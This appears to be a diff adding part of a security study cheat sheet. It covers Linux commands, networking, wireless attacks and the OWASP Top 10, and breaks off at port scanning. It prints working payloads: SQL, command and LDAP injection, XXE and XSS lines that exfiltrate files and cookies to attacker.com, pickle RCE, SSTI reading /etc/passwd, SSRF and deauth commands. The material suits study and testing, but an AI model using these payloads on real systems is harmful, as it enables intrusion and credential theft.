+├── /proc          # Process information pseudo-filesystem
+├── /root          # Root user's home
+├── /sbin          # System binaries (init, fdisk)
+├── /srv           # Service data
+├── /sys           # Sysfs kernel interface
+├── /tmp           # Temporary files (often cleared on boot)
+├── /usr           # User programs and data
+│   ├── /bin       # User commands
+│   ├── /local     # Locally installed software
+│   └── /share     # Architecture-independent data
+└── /var           # Variable data (logs, mail, cache)
+    └── /log       # System logs
+```
+
+#### Linux Commands - Complete Reference
+```bash
+# File Operations
+ls -lah                    # List all with human-readable sizes
+locate filename            # Fast DB-based file search
+whereis command           # Find binary, source, man page
+which command             # Show command path
+find / -type f -name "*.txt" 2>/dev/null   # Find files, hide errors
+grep -r "pattern" /path   # Recursive text search
+cat > file                # Interactive write mode (Ctrl+D to exit)
+cat >> file               # Interactive append mode
+touch file                # Create empty file or update timestamp
+mv source dest            # Move/rename
+rm -rf directory          # Force recursive delete
+rmdir directory           # Remove empty directory
+head -n 20 file           # First 20 lines
+tail -n 20 file           # Last 20 lines
+tail -n+200 file          # Start from line 200
+nl file                   # Number lines
+sed 's/old/new/g' file    # Replace text
+more/less file            # Paginated viewing
+
+# Network Configuration
+ifconfig eth0 192.168.1.100/24              # Set IP
+ifconfig eth0 down                          # Disable interface
+ifconfig eth0 hw ether 00:11:22:33:44:55   # Change MAC
+ifconfig eth0 up                            # Enable interface
+route add default gw 192.168.1.1           # Add gateway
+dhclient eth0                               # Request DHCP IP
+iwconfig                                    # Wireless settings
+
+# DNS Tools
+dig google.com ns         # Query nameservers
+dig @8.8.8.8 google.com  # Use specific DNS
+nslookup google.com      # Basic DNS lookup
+host google.com          # DNS lookup
+
+# Process Management
+ps aux                    # All processes with details
+top                      # Interactive process monitor
+htop                     # Better process monitor
+nice -n 10 command       # Run with lower priority
+renice -n 5 -p PID      # Change process priority
+kill -SIGHUP PID        # Send HUP signal (reload)
+kill -9 PID             # Force kill (SIGKILL)
+killall processname     # Kill by name
+jobs                    # List background jobs
+bg %1                   # Background job 1
+fg %1                   # Foreground job 1
+nohup command &         # Run immune to hangups
+
+# System Information
+uname -a                 # Kernel version
+cat /proc/version       # Detailed kernel info
+lsb_release -a          # Distribution info
+df -h                   # Disk usage human-readable
+du -sh directory        # Directory size
+free -h                 # Memory usage
+lsblk                   # Block devices tree
+lsusb                   # USB devices
+lspci                   # PCI devices
+dmesg                   # Kernel messages
+journalctl              # Systemd logs
+systemctl status        # Service status
+
+# User Management
+adduser username        # Interactive user creation
+useradd username       # Low-level user add
+passwd username        # Change password
+passwd -e username     # Force password change
+passwd -l username     # Lock account
+passwd -u username     # Unlock account
+chown user:group file  # Change ownership
+chmod 755 file         # Change permissions
+umask 022             # Default permission mask
+id                    # Current user info
+groups                # Current user's groups
+su username           # Switch user
+sudo command          # Execute as root
+visudo                # Edit sudoers safely
+vipw                  # Edit passwd safely
+vigr                  # Edit groups safely
+
+# Package Management
+apt update                      # Update package list
+apt upgrade                     # Upgrade packages
+apt dist-upgrade               # Distribution upgrade
+apt install package            # Install package
+apt remove package             # Remove package  
+apt purge package              # Remove with configs
+apt-cache search term          # Search packages
+apt-get autoremove             # Remove unused
+dpkg -i package.deb           # Install .deb file
+dpkg -l                       # List installed packages
+yum install package           # RedHat/CentOS install
+rpm -qa                       # List RPM packages
+pip install package           # Python packages
+npm install package           # Node packages
+
+# Archive & Compression
+tar -cf archive.tar files     # Create tar
+tar -xf archive.tar          # Extract tar
+tar -czf archive.tar.gz files # Create gzipped tar
+tar -xzf archive.tar.gz      # Extract gzipped tar
+gzip file                    # Compress file
+gunzip file.gz               # Decompress
+zip -r archive.zip directory # Create zip
+unzip archive.zip            # Extract zip
+dd if=input of=output bs=4M  # Bit-by-bit copy
+
+# Shell Features
+history                      # Command history
+!!                          # Previous command
+!30                         # Run command 30 from history
+sudo !!                     # Run previous as sudo
+alias ll='ls -la'           # Create alias
+unalias ll                  # Remove alias
+export VAR=value            # Set environment variable
+echo $PATH                  # Show PATH
+source ~/.bashrc            # Reload config
+eval "command"              # Execute string as command
+exec command                # Replace shell with command
+type command                # Show command type
+which command               # Show command location
+```
+
+#### Linux Special Features
+
+##### File Permissions Deep Dive
+```
+rwxrwxrwx = User|Group|Other
+421 421 421 = Permission bits
+
+r (4) = read
+w (2) = write  
+x (1) = execute
+
+Special permissions:
+SUID (4000) - Run as file owner
+SGID (2000) - Run as group owner
+Sticky (1000) - Only owner can delete
+
+chmod 4755 file    # SUID + rwxr-xr-x
+chmod u+s file     # Add SUID
+find / -perm -4000 # Find SUID files
+```
+
+##### Shell Variables & Environment
+```bash
+# Variable types
+LOCAL_VAR=value              # Local to shell
+export GLOBAL_VAR=value      # Environment variable
+readonly CONST_VAR=value     # Read-only
+
+# Important variables
+$HOME      # User home directory
+$PATH      # Command search path
+$USER      # Current username
+$SHELL     # Current shell
+$PWD       # Current directory
+$OLDPWD    # Previous directory
+$?         # Last command exit status
+$$         # Current process PID
+$!         # Last background PID
+$0         # Script/shell name
+$1-$9      # Positional parameters
+$#         # Parameter count
+$*         # All parameters as string
+$@         # All parameters as array
+
+# Shell levels
+echo $SHLVL    # Shell nesting level
+
+# Modify PATH
+PATH=$PATH:/new/directory
+export PATH
+```
+
+##### Redirection & Pipes
+```bash
+command > file      # Redirect stdout
+command 2> file     # Redirect stderr  
+command &> file     # Redirect both
+command >> file     # Append stdout
+command < file      # Input from file
+command1 | command2 # Pipe output
+2>/dev/null        # Discard errors
+&>/dev/null        # Discard all output
+```
+
+##### Cron & Scheduling
+```bash
+# Crontab format: minute hour day month weekday command
+* * * * * command           # Every minute
+0 * * * * command          # Every hour
+0 0 * * * command          # Daily at midnight
+0 0 * * 0 command          # Weekly on Sunday
+0 0 1 * * command          # Monthly on 1st
+
+# At command
+at 1:00am                  # Schedule for 1 AM
+at now + 1 hour           # In one hour
+atq                       # List scheduled
+atrm 1                    # Remove job 1
+
+# Systemd timers (modern)
+systemctl list-timers      # Show timers
+```
+
+### File Systems
+
+#### Windows File Systems
+- **FAT16**: Legacy, max 2GB partition
+- **FAT32**: Legacy, max 4GB file size
+- **NTFS**: Modern, supports permissions, encryption
+- **ReFS**: Resilient File System for servers
+- **ExFAT**: For flash drives, no 4GB limit
+
+#### Linux File Systems
+- **ext2/3/4**: Standard Linux filesystems (4 is current)
+- **XFS**: High-performance, good for large files
+- **Btrfs**: Copy-on-write with snapshots
+- **ZFS**: Advanced with built-in RAID
+- **ReiserFS**: Efficient for small files (deprecated)
+- **tmpfs**: RAM-based temporary filesystem
+
+#### Special File Types
+- **Character devices (c)**: Stream I/O (keyboards, serial)
+- **Block devices (b)**: Block I/O (hard drives)
+- **Symbolic links**: Shortcuts to files
+- **Hard links**: Multiple names for same file
+- **Named pipes (FIFO)**: Inter-process communication
+- **Sockets**: Network/IPC endpoints
+
+---
+
+## Networking & Infrastructure
+
+### Network Models & Protocols
+
+#### OSI Model (7 Layers)
+1. **Physical**: Electrical signals, cables
+2. **Data Link**: Ethernet, switches, MAC addresses
+3. **Network**: IP, routing, ICMP
+4. **Transport**: TCP/UDP, ports
+5. **Session**: NetBIOS, SQL sessions
+6. **Presentation**: SSL/TLS, compression
+7. **Application**: HTTP, FTP, SMTP
+
+#### TCP/IP Model (4 Layers)
+1. **Network Access**: Physical + Data Link
+2. **Internet**: IP routing
+3. **Transport**: TCP/UDP
+4. **Application**: All upper layers
+
+### IP Addressing & Subnetting
+
+#### Private IP Ranges (RFC 1918)
+```
+10.0.0.0 - 10.255.255.255       (10.0.0.0/8)     - Class A
+172.16.0.0 - 172.31.255.255     (172.16.0.0/12)  - Class B  
+192.168.0.0 - 192.168.255.255   (192.168.0.0/16) - Class C
+127.0.0.0 - 127.255.255.255     (127.0.0.0/8)    - Loopback
+169.254.0.0 - 169.254.255.255   (169.254.0.0/16) - APIPA
+```
+
+#### Additional Special Ranges
+```
+100.64.0.0 - 100.127.255.255    - Carrier-grade NAT
+192.0.0.0 - 192.0.0.255         - IETF Protocol assignments
+198.18.0.0 - 198.19.255.255     - Network benchmark testing
+```
+
+#### CIDR Notation Reference
+| CIDR | Subnet Mask | Binary | Hosts | 
+|------|-------------|--------|-------|
+| /8 | 255.0.0.0 | 11111111.00000000... | 16,777,214 |
+| /16 | 255.255.0.0 | 11111111.11111111... | 65,534 |
+| /24 | 255.255.255.0 | ...11111111.00000000 | 254 |
+| /25 | 255.255.255.128 | ...11111111.10000000 | 126 |
+| /26 | 255.255.255.192 | ...11111111.11000000 | 62 |
+| /27 | 255.255.255.224 | ...11111111.11100000 | 30 |
+| /28 | 255.255.255.240 | ...11111111.11110000 | 14 |
+| /29 | 255.255.255.248 | ...11111111.11111000 | 6 |
+| /30 | 255.255.255.252 | ...11111111.11111100 | 2 |
+
+### Core Network Protocols
+
+#### TCP (Transmission Control Protocol)
+- **Connection-oriented**: Reliable delivery
+- **Three-way handshake**: SYN → SYN-ACK → ACK
+- **Four-way termination**: FIN → ACK → FIN → ACK
+- **TCP Flags**:
+  - URG: Urgent pointer field significant
+  - ACK: Acknowledgment field significant
+  - PSH: Push function
+  - RST: Reset connection
+  - SYN: Synchronize sequence numbers
+  - FIN: No more data from sender
+
+#### UDP (User Datagram Protocol)
+- **Connectionless**: Fire and forget
+- **No guarantee**: May lose packets
+- **Lower overhead**: Faster than TCP
+- **Use cases**: DNS, streaming, gaming
+
+#### ICMP (Internet Control Message Protocol)
+- **Ping**: Echo request/reply
+- **Traceroute**: TTL exceeded messages
+- **Errors**: Destination unreachable, redirect
+
+#### Important Protocols & Ports
+```
+20/21   - FTP (Data/Control)
+22      - SSH/SCP/SFTP
+23      - Telnet (unencrypted)
+25      - SMTP (email sending)
+53      - DNS (UDP normally, TCP for zone transfers)
+67/68   - DHCP (Server/Client)
+69      - TFTP
+80      - HTTP
+110     - POP3 (email retrieval)
+123     - NTP (time sync)
+135     - RPC/DCE endpoint mapper
+137-139 - NetBIOS
+143     - IMAP (email)
+161/162 - SNMP (monitoring)
+389     - LDAP
+443     - HTTPS
+445     - SMB/CIFS (Windows shares)
+514     - Syslog
+636     - LDAPS (secure)
+993     - IMAPS
+995     - POP3S
+1433    - MS SQL Server
+1521    - Oracle
+3306    - MySQL/MariaDB
+3389    - RDP (Remote Desktop)
+5432    - PostgreSQL
+5900    - VNC
+8080    - HTTP alternate
+8443    - HTTPS alternate
+```
+
+### Network Devices & Infrastructure
+
+#### Device Types
+- **Switch**: Layer 2 (MAC-based) or Layer 3 (routing capable)
+- **Router**: Layer 3 routing between networks
+- **Firewall**: Stateful/stateless packet filtering
+- **IDS/IPS**: Intrusion Detection/Prevention
+- **Load Balancer**: Distribute traffic
+- **WAF**: Web Application Firewall
+
+#### Network Infrastructure Attacks
+- **ARP Spoofing**: Poison ARP cache
+- **VLAN Hopping**: Jump between VLANs
+- **STP Attacks**: Spanning Tree manipulation
+- **CDP/LLDP**: Information disclosure
+- **HSRP/VRRP**: Redundancy protocol attacks
+
+### Wireless Security
+
+#### WiFi Encryption Evolution
+1. **WEP (Wired Equivalent Privacy)**: Broken, 24-bit IV
+2. **WPA (WiFi Protected Access)**: TKIP, better than WEP
+3. **WPA2-PSK**: AES encryption, pre-shared key
+4. **WPA2-Enterprise**: RADIUS authentication
+5. **WPA3**: Latest, SAE handshake, forward secrecy
+
+#### Wireless Attack Types
+- **Evil Twin**: Fake access point with same SSID
+- **Deauth Attack**: Force clients to disconnect
+- **WPS Attack**: Brute force 8-digit PIN
+- **PMKID Attack**: No handshake needed for WPA2
+- **Karma Attack**: Respond to any probe request
+
+#### Wireless Key Terms
+- **ESSID/SSID**: Network name
+- **BSSID**: Access point MAC address
+- **Channel**: Frequency subdivision (1-14)
+- **Power/RSSI**: Signal strength
+- **dBm**: Decibel-milliwatts (signal measurement)
+
+#### Wireless Tools & Commands
+```bash
+# Aircrack-ng suite
+airmon-ng start wlan0              # Monitor mode
+airodump-ng wlan0mon              # Scan networks
+airodump-ng -c 6 --bssid XX:XX:XX wlan0mon -w capture
+aireplay-ng -0 10 -a BSSID wlan0mon  # Deauth attack
+aircrack-ng -w wordlist.txt capture-01.cap
+
+# Other wireless tools
+iwconfig                           # Configure wireless
+iwlist wlan0 scan                 # Scan networks
+iw dev wlan0 scan                 # Modern scanning
+macchanger -r wlan0               # Random MAC
+
+# Bluetooth
+hciconfig                         # Configure Bluetooth
+hcitool scan                      # Scan devices
+hcidump                          # Packet capture
+l2ping MAC                       # Bluetooth ping
+sdptool browse MAC               # Service discovery
+```
+
+### VPN Technologies
+
+#### IPSec Components
+- **AH (Authentication Header)**: Integrity only
+- **ESP (Encapsulating Security Payload)**: Encryption + integrity
+- **IKE (Internet Key Exchange)**: Key negotiation
+- **ISAKMP**: Security association framework
+- **SA (Security Association)**: Connection parameters
+
+#### VPN Types
+- **Site-to-Site**: Connect networks
+- **Remote Access**: Individual users
+- **SSL/TLS VPN**: Browser-based
+- **IPSec VPN**: Network layer
+- **PPTP**: Deprecated, weak encryption
+- **L2TP/IPSec**: Layer 2 tunneling with IPSec
+- **OpenVPN**: Open source SSL/TLS
+- **WireGuard**: Modern, simple, fast
+
+### Network Security Concepts
+
+#### Firewall Types
+- **Packet Filter**: Simple rule-based (stateless)
+- **Stateful**: Tracks connection state
+- **Application Layer**: Deep packet inspection
+- **Next-Gen (NGFW)**: IPS + application awareness
+- **UTM**: Unified Threat Management (all-in-one)
+- **Web Application Firewall (WAF)**: HTTP/HTTPS specific
+
+#### Firewall Rules (iptables/netfilter)
+```bash
+# Actions: ACCEPT, DROP, REJECT, LOG
+# Chains: INPUT, OUTPUT, FORWARD
+
+iptables -A INPUT -p tcp --dport 22 -j ACCEPT
+iptables -A INPUT -s 192.168.1.0/24 -j ACCEPT
+iptables -A INPUT -m state --state ESTABLISHED,RELATED -j ACCEPT
+iptables -P INPUT DROP           # Default deny
+```
+
+#### Network Monitoring & IDS
+- **SPAN/Mirror Ports**: Copy traffic for analysis
+- **TAPs**: Physical network taps
+- **NetFlow/sFlow**: Traffic statistics
+- **Full Packet Capture**: Complete traffic recording
+- **Signature-based IDS**: Known attack patterns
+- **Anomaly-based IDS**: Behavioral detection
+
+### DNS (Domain Name System)
+
+#### DNS Record Types
+- **A**: IPv4 address
+- **AAAA**: IPv6 address
+- **CNAME**: Canonical name (alias)
+- **MX**: Mail exchanger
+- **NS**: Name server
+- **TXT**: Text data (SPF, DKIM)
+- **SOA**: Start of Authority
+- **PTR**: Reverse DNS
+- **SRV**: Service record
+
+#### DNS Security
+- **DNSSEC**: Cryptographic signing
+- **DNS over HTTPS (DoH)**: Encrypted queries
+- **DNS over TLS (DoT)**: Encrypted queries
+- **SPF**: Sender Policy Framework
+- **DKIM**: DomainKeys Identified Mail
+- **DMARC**: Domain-based Message Authentication
+
+### VoIP Security
+
+#### VoIP Attacks
+- **Eavesdropping**: Unencrypted RTP streams
+- **VLAN Hopping**: Access voice VLAN
+- **Toll Fraud**: Unauthorized calls
+- **SPIT**: Spam over Internet Telephony
+- **Registration Hijacking**: Steal SIP credentials
+- **Caller ID Spoofing**: Fake originating number
+
+---
+
+## Web Application Security
+
+### HTTP Fundamentals
+
+#### HTTP Request Structure
+```http
+GET /path/to/resource HTTP/1.1
+Host: www.example.com
+User-Agent: Mozilla/5.0
+Accept: text/html
+Cookie: session=abc123
+```
+
+#### HTTP Response Structure
+```http
+HTTP/1.1 200 OK
+Content-Type: text/html
+Content-Length: 1234
+Set-Cookie: session=abc123; HttpOnly; Secure
+
+<html>...
+```
+
+#### HTTP Methods
+- **GET**: Retrieve resource (should be safe/idempotent)
+- **POST**: Submit data (not idempotent)
+- **PUT**: Update/create resource
+- **DELETE**: Remove resource
+- **HEAD**: Like GET but headers only
+- **OPTIONS**: Allowed methods (CORS preflight)
+- **PATCH**: Partial update
+- **TRACE**: Echo request (dangerous)
+- **CONNECT**: Establish tunnel
+
+#### Important HTTP Headers
+```
+# Request Headers
+Host: target.com               # Required in HTTP/1.1
+User-Agent: Browser/1.0        # Client identification
+Referer: https://source.com    # Previous page
+Cookie: name=value             # Session data
+Authorization: Bearer token    # Auth credentials
+X-Forwarded-For: 1.2.3.4      # Original client IP
+
+# Response Headers
+Set-Cookie: name=value; Secure; HttpOnly; SameSite=Strict
+X-Frame-Options: DENY          # Clickjacking protection
+X-Content-Type-Options: nosniff # MIME type enforcement
+Content-Security-Policy: default-src 'self'  # XSS protection
+Strict-Transport-Security: max-age=31536000  # Force HTTPS
+Access-Control-Allow-Origin: * # CORS policy
+```
+
+### OWASP Top 10 Deep Dive
+
+#### 1. Injection Attacks
+
+##### SQL Injection
+```sql
+-- Authentication bypass
+admin' --
+admin' OR '1'='1
+' OR 1=1;--
+
+-- Union-based extraction
+' UNION SELECT null,database(),version()--
+' UNION SELECT null,table_name FROM information_schema.tables--
+
+-- Blind SQL injection (Boolean)
+' AND 1=1-- (true)
+' AND 1=2-- (false)
+' AND SUBSTRING(database(),1,1)='a'--
+
+-- Blind SQL injection (Time-based)
+' AND SLEEP(5)--
+' AND IF(1=1,SLEEP(5),0)--
+' AND (SELECT * FROM (SELECT(SLEEP(5)))a)--
+
+-- Error-based injection
+' AND extractvalue(1,concat(0x7e,database()))--
+' AND updatexml(1,concat(0x7e,database()),1)--
+
+-- Second-order injection
+-- Username stored: admin'-- (used later in password reset)
+```
+
+##### Command Injection
+```bash
+; ls -la                   # Command separator
+| whoami                   # Pipe to new command
+|| ping -c 1 attacker.com  # OR operator
+& net user                 # Background + new command
+&& id                      # AND operator
+`id`                       # Command substitution
+$(whoami)                  # Command substitution
+{cat,/etc/passwd}          # Brace expansion
+```
+
+##### NoSQL Injection
+```javascript
+// MongoDB authentication bypass
+{"username": {"$ne": null}, "password": {"$ne": null}}
+{"username": "admin", "password": {"$gt": ""}}
+
+// Extraction with regex
+{"username": "admin", "password": {"$regex": "^a"}}
+{"username": {"$in": ["admin", "user"]}}
+```
+
+##### LDAP Injection
+```
+# Authentication bypass
+admin)(&(password=*))
+*)(uid=*))(|(uid=*
+
+# Data extraction
+*)(mail=*))
+```
+
+##### XXE (XML External Entity)
+```xml
+<!-- Basic file read -->
+<!DOCTYPE test [
+  <!ENTITY xxe SYSTEM "file:///etc/passwd">
+]>
+<test>&xxe;</test>
+
+<!-- Out-of-band extraction -->
+<!DOCTYPE test [
+  <!ENTITY % remote SYSTEM "http://attacker.com/xxe.dtd">
+  %remote;
+]>
+
+<!-- XXE in DTD file (xxe.dtd) -->
+<!ENTITY % file SYSTEM "file:///etc/passwd">
+<!ENTITY % eval "<!ENTITY &#x25; exfil SYSTEM 'http://attacker.com/?data=%file;'>">
+%eval;
+%exfil;
+```
+
+#### 2. Broken Authentication
+
+##### Common Issues
+- Default credentials (admin:admin, root:toor)
+- Weak passwords allowed
+- Missing account lockout
+- Session fixation
+- Predictable session tokens
+- Missing 2FA/MFA
+- Insecure password reset
+
+##### Attack Examples
+```python
+# Race condition on account creation
+import threading
+def register():
+    requests.post('/register', data={'username': 'admin'})
+    
+threads = [threading.Thread(target=register) for _ in range(10)]
+for t in threads: t.start()
+
+# Session fixation
+# 1. Attacker gets session: PHPSESSID=attacker123
+# 2. Sends victim: http://site.com/?PHPSESSID=attacker123
+# 3. Victim logs in with attacker's session
+```
+
+#### 3. Sensitive Data Exposure
+
+##### Common Exposures
+- Unencrypted data transmission (HTTP not HTTPS)
+- Weak encryption algorithms (DES, MD5)
+- Improper key management
+- Browser caching sensitive data
+- Logs containing passwords
+- Error messages with stack traces
+
+##### Discovery Techniques
+```bash
+# Check SSL/TLS
+nmap --script ssl-enum-ciphers -p 443 target.com
+testssl.sh target.com
+
+# Check response headers
+curl -I https://target.com
+# Look for: Cache-Control, Pragma, Expires
+
+# Check robots.txt, sitemap.xml
+curl https://target.com/robots.txt
+```
+
+#### 4. XML External Entities (XXE)
+
+See XXE section above for payloads.
+
+#### 5. Broken Access Control
+
+##### IDOR (Insecure Direct Object Reference)
+```
+# Accessing other users' data
+/user?id=123 → /user?id=124
+/download?file=report.pdf → /download?file=../etc/passwd
+
+# Mass assignment
+POST /user/update
+{"name": "user", "role": "admin"}  # Elevate privileges
+```
+
+##### Privilege Escalation
+```
+# Horizontal: Access same-level user's data
+/api/user/1234/profile → /api/user/1235/profile
+
+# Vertical: Access admin functions
+/user/dashboard → /admin/dashboard
+```
+
+#### 6. Security Misconfiguration
+
+##### Common Issues
+- Default configurations unchanged
+- Unnecessary features enabled
+- Default accounts active
+- Verbose error messages
+- Directory listing enabled
+- Missing security headers
+- Outdated software/frameworks
+
+##### Discovery
+```bash
+# Check for defaults
+nikto -h target.com
+dirb http://target.com /usr/share/wordlists/
+
+# Version disclosure
+curl -I target.com
+# Look for: Server, X-Powered-By, X-AspNet-Version
+
+# Configuration files
+/phpinfo.php
+/.git/config
+/web.config
+/.env
+/config.php.bak
+```
+
+#### 7. Cross-Site Scripting (XSS)
+
+##### XSS Types
+- **Reflected**: Immediate response from input
+- **Stored**: Persisted in database
+- **DOM-based**: Client-side JS manipulation
+
+##### XSS Payloads
+```javascript
+// Basic
+<script>alert('XSS')</script>
+<img src=x onerror=alert('XSS')>
+<svg onload=alert('XSS')>
+
+// Filter bypasses
+<ScRiPt>alert('XSS')</ScRiPt>  // Case variation
+<<script>script>alert('XSS')<</script>/script>  // Nested
+&#60;script&#62;alert('XSS')&#60;/script&#62;  // HTML entities
+\x3cscript\x3ealert('XSS')\x3c/script\x3e  // Hex encoding
+
+// DOM XSS
+#<img src=x onerror=alert('XSS')>
+javascript:alert('XSS')
+
+// Polyglot XSS (works in multiple contexts)
+jaVasCript:/*-/*`/*\`/*'/*"/**/(/* */oNcliCk=alert() )//%0D%0A%0d%0a//</stYle/</titLe/</teXtarEa/</scRipt/--!>\x3csVg/<sVg/oNloAd=alert()//>\x3e
+
+// Cookie stealing
+<script>document.location='http://attacker.com/steal?c='+document.cookie</script>
+```
+
+#### 8. Insecure Deserialization
+
+##### Attack Vectors
+```python
+# Python pickle exploitation
+import pickle
+import os
+
+class RCE:
+    def __reduce__(self):
+        return (os.system, ('whoami',))
+
+payload = pickle.dumps(RCE())
+
+# Java - using ysoserial
+java -jar ysoserial.jar CommonsCollections1 'whoami' > payload.ser
+
+# PHP object injection
+O:8:"Example":1:{s:4:"cmd";s:6:"whoami";}
+```
+
+#### 9. Using Components with Known Vulnerabilities
+
+##### Discovery Methods
+```bash
+# Version identification
+wappalyzer
+builtwith.com
+retire.js  # JavaScript libraries
+npm audit  # Node packages
+safety check  # Python packages
+
+# Vulnerability databases
+cve.mitre.org
+nvd.nist.gov
+exploit-db.com
+```
+
+#### 10. Insufficient Logging & Monitoring
+
+##### What to Log
+- Authentication attempts
+- Access control failures  
+- Input validation errors
+- Application errors
+- Administrative actions
+
+##### What NOT to Log
+- Passwords
+- Credit card numbers
+- Sensitive personal data
+- Session tokens
+- Encryption keys
+
+### Advanced Web Vulnerabilities
+
+#### SSRF (Server-Side Request Forgery)
+
+##### Attack Patterns
+```
+# Access internal resources
+http://vulnerable.com/fetch?url=http://169.254.169.254/latest/meta-data/  # AWS
+http://vulnerable.com/fetch?url=http://192.168.1.10/admin
+http://vulnerable.com/fetch?url=file:///etc/passwd
+http://vulnerable.com/fetch?url=gopher://localhost:3306/
+
+# Bypass filters
+http://vulnerable.com/fetch?url=http://2130706433/  # Decimal IP for 127.0.0.1
+http://vulnerable.com/fetch?url=http://0x7f.0.0.1/  # Hex IP
+http://vulnerable.com/fetch?url=http://localhost@attacker.com  # @ confusion
+http://vulnerable.com/fetch?url=http://attacker.com#@target.com  # Fragment
+```
+
+##### Blind SSRF Detection
+- DNS pingback: `http://unique.burpcollaborator.net`
+- Time delays: `http://slowserver.com`
+- Error differences: Valid vs invalid targets
+
+#### CSRF (Cross-Site Request Forgery)
+
+##### Attack Requirements
+1. Relevant action (state change)
+2. Cookie-based authentication
+3. No unpredictable parameters
+
+##### CSRF Defense Bypass
+```javascript
+// Change method
+GET instead of POST
+
+// Content-Type bypass
+application/x-www-form-urlencoded instead of application/json
+
+// Referer bypass
+Referer: https://target.com.attacker.com
+Referer: https://target.com@attacker.com
+```
+
+#### Template Injection
+
+##### Server-Side Template Injection (SSTI)
+```
+# Detection
+{{7*7}}  → 49 (Jinja2, Twig)
+${7*7}   → 49 (Freemarker)
+<%= 7*7 %> → 49 (ERB)
+${{7*7}} → 49 (Velocity)
+
+# Exploitation (Jinja2)
+{{config.items()}}
+{{''.__class__.__mro__[2].__subclasses__()}}
+{{''.__class__.__mro__[2].__subclasses__()[40]('/etc/passwd').read()}}
+```
+
+##### Client-Side Template Injection
+```javascript
+// AngularJS
+{{constructor.constructor('alert(1)')()}}
+{{$on.constructor('alert(1)')()}}
+```
+
+#### Race Conditions
+
+##### Common Targets
+- Coupon/voucher redemption
+- Money transfers
+- Vote counting
+- Account creation
+- File upload + processing
+
+##### Exploitation
+```python
+import threading
+import requests
+
+def race_request():
+    requests.post('/transfer', data={'amount': 100})
+
+# Create multiple threads
+threads = []
+for i in range(50):
+    t = threading.Thread(target=race_request)
+    threads.append(t)
+    
+# Start simultaneously
+for t in threads:
+    t.start()
+```
+
+#### HTTP Request Smuggling
+
+##### CL.TE (Content-Length then Transfer-Encoding)
+```http
+POST / HTTP/1.1
+Host: vulnerable.com
+Content-Length: 13
+Transfer-Encoding: chunked
+
+0
+
+SMUGGLED
+```
+
+##### TE.CL (Transfer-Encoding then Content-Length)
+```http
+POST / HTTP/1.1
+Host: vulnerable.com
+Transfer-Encoding: chunked
+Content-Length: 3
+
+8
+SMUGGLED
+0
+```
+
+#### Cache Poisoning
+
+##### Web Cache Poisoning
+```http
+GET / HTTP/1.1
+Host: vulnerable.com
+X-Forwarded-Host: attacker.com
+
+# If cached, poisoned response served to all users
+```
+
+##### DNS Cache Poisoning
+- Spoofed responses with long TTL
+- Kaminsky attack
+- DNSSEC prevents this
+
+#### HTTP Parameter Pollution (HPP)
+
+##### Server Behavior Differences
+```
+# PHP/Apache: Last value
+?param=1&param=2  → param=2
+
+# ASP.NET/IIS: Concatenated
+?param=1&param=2  → param=1,2
+
+# Tomcat: First value
+?param=1&param=2  → param=1
+```
+
+##### Attack Examples
+```
+# Bypass filters
+/search?q="><script&q=>alert(1)</script>
+
+# Override parameters  
+/transfer?to=attacker&amount=100&to=victim
+```
+
+#### WebSocket Security
+
+##### Common Issues
+- No origin validation
+- No authentication on upgrade
+- Clear text transmission
+- Message injection
+
+##### Testing WebSockets
+```javascript
+// Browser console
+var ws = new WebSocket('wss://target.com/ws');
+ws.onmessage = function(e) { console.log(e.data); }
+ws.send('{"test":"data"}');
+```
+
+#### CORS Misconfiguration
+
+##### Vulnerable Configurations
+```
+# Reflects any origin
+Access-Control-Allow-Origin: null
+Access-Control-Allow-Origin: *
+Access-Control-Allow-Credentials: true
+
+# Dynamic origin without validation
+Origin: https://attacker.com
+Access-Control-Allow-Origin: https://attacker.com
+```
+
+#### Subdomain Takeover
+
+##### Vulnerable Services
+- GitHub Pages
+- Heroku
+- Amazon S3
+- Azure
+- Shopify
+- Fastly
+
+##### Discovery
+```bash
+# Find CNAMEs pointing to services
+dig CNAME sub.target.com
+
+# Check if pointing to unclaimed resource
+# If NXDOMAIN or specific error → vulnerable
+```
+
+#### Business Logic Flaws
+
+##### Common Flaws
+- Negative price values
+- Integer overflow in quantities
+- Missing steps in workflow
+- Time-of-check vs time-of-use
+- Improper rate limiting
+
+##### Example: Purchase Flow Bypass
+```
+Normal: Cart → Payment → Confirmation
+Attack: Cart → Confirmation (skip payment)
+```
+
+---
+
+## Penetration Testing & Red Team Operations
+
+### Methodology & Frameworks
+
+#### Penetration Testing Lifecycle
+1. **Pre-engagement**: Scope, rules, contracts
+2. **Reconnaissance**: Passive and active info gathering
+3. **Scanning**: Port scanning, vulnerability scanning
+4. **Exploitation**: Gaining initial access
+5. **Post-Exploitation**: Privilege escalation, lateral movement
+6. **Maintaining Access**: Persistence, backdoors
+7. **Covering Tracks**: Log manipulation, cleanup
+8. **Reporting**: Findings and remediation
+
+#### Kill Chain Model
+1. **Reconnaissance**: Research target
+2. **Weaponization**: Create exploit
+3. **Delivery**: Send to target
+4. **Exploitation**: Execute code
+5. **Installation**: Install malware
+6. **Command & Control**: Establish C2
+7. **Actions on Objectives**: Achieve goals
+
+#### MITRE ATT&CK Framework
+- **Tactics**: Why (objectives)
+- **Techniques**: How (methods)
+- **Procedures**: Specific implementations
+
+#### Red Team vs Penetration Test
+- **Penetration Test**: Find vulnerabilities, time-boxed, known to defenders
+- **Red Team**: Simulate APT, long-term, covert, test detection/response
+- **Purple Team**: Collaborative, improve defenses
+- **Assumed Breach**: Start post-compromise, test response
+
+### Reconnaissance (Information Gathering)
+
+#### Passive Reconnaissance
+
+##### OSINT Sources
+```bash
+# DNS Enumeration
+dnsrecon -d target.com
+dnsenum target.com
+fierce -dns target.com
+
+# Subdomain Discovery
+sublist3r -d target.com
+amass enum -d target.com
+subfinder -d target.com
+
+# Certificate Transparency
+crt.sh/?q=%25.target.com
+
+# Web Archives
+waybackmachine target.com
+
+# Code Repositories  
+gitrob
+trufflehog https://github.com/target
+
+# Search Engines
+site:target.com filetype:pdf
+site:target.com intext:"password"
+site:linkedin.com "target company"
+
+# Metadata
+metagoofil -d target.com -t pdf,doc,xls
+exiftool document.pdf
+```
+
+##### People/Employee OSINT
+- LinkedIn: Employee enumeration, technologies used
+- Facebook/Twitter: Personal info, social engineering
+- GitHub: Code, credentials, internal tools
+- Breach databases: Leaked credentials
+- Google dorking: `site:linkedin.com "Target Corp" "System Administrator"`
+
+#### Active Reconnaissance
+
+##### Port Scanning
+```bash
+# Network sweep
+nmap -sn 192.168.1.0/24          # Ping sweep
+
+# Port scanning
+nmap -sS -sV -O target           # SYN scan, version, OS detection
